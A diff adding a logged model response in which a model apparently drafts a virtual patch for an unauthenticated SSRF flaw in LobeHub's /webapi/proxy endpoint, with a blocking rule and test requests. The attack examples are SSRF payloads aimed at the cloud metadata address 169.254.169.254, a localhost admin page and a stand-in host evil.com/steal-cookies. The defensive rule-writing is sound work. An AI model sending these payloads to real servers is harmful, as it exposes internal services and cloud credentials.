@@ -1,0 +1,149 @@
+{
+ "request_sha256": "3a3c9e01ce0d1568445ed60945a45b5039ef3a491a35db192975d1c11c873cef",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "Unauthenticated attacker can make arbitrary outbound HTTP requests from LobeHub's infrastructure via the /webapi/proxy endpoint, leak Vercel deployment details, and inject cookies on lobehub.com through reflected Set-Cookie headers.",
+          "invariant": "The /webapi/proxy endpoint must require authentication before fetching any user-supplied URL; unauthenticated requests must be rejected.",
+          "attacker_inputs": "POST /webapi/proxy with a URL in the request body (parameter name unknown, likely 'url', 'target', or similar). No authentication headers or cookies required.",
+          "legitimate_traffic": "Authenticated users (via session cookie, Authorization header, or API key) POST to /webapi/proxy with a URL to fetch for legitimate proxy functionality.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST"
+          ],
+          "input_locations": [
+           "json_body",
+           "form_body"
+          ],
+          "fix_kind": "adds_authentication"
+         },
+         "rules": [
+          {
+           "rationale": "The advisory states the /webapi/proxy endpoint accepts a URL in the POST body and fetches it server-side without any authentication. The fix (v2.1.57) adds authentication. This rule blocks any request to /webapi/proxy that carries no credential of any kind (no Authorization header, no Cookie header, no API-key/token header or parameter).",
+           "methods": [
+            "POST"
+           ],
+           "path_match": "route",
+           "path": "/webapi/proxy",
+           "conditions": [
+            {
+             "target": "CREDENTIALS",
+             "operator": "absent"
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"http://169.254.169.254/latest/meta-data/\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"http://localhost:8080/admin\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/x-www-form-urlencoded"
+            }
+           ],
+           "content_type": "application/x-www-form-urlencoded",
+           "body": "url=http://evil.com/steal-cookies"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Authorization",
+             "value": "Bearer valid-token-123"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://api.example.com/data\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "Cookie",
+             "value": "session=abc123; user=john"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://cdn.example.com/image.png\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/webapi/proxy",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-API-Key",
+             "value": "sk_live_abcdef123456"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"url\": \"https://webhook.site/legitimate\"}"
+          }
+         ]
+        },
+        "id": "call-26f236b0-ada3-483f-966e-2a59fe2c2a53"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 5769,
+   "candidatesTokenCount": 1843,
+   "thoughtsTokenCount": 1017
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
